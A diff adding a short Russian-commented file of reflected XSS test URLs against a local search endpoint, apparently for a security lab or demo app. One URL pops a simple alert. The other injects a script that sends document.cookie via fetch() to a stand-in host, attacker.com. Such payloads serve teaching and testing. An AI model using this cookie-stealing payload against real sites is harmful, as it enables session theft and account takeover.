@@ -1,0 +1,7 @@
+# Reflected XSS - URL для поиска
+
+# Простой alert
+http://localhost:5000/search?q=<script>alert('XSS')</script>
+
+# Кража cookies
+http://localhost:5000/search?q=<script>fetch('http://attacker.com?c='+document.cookie)</script>
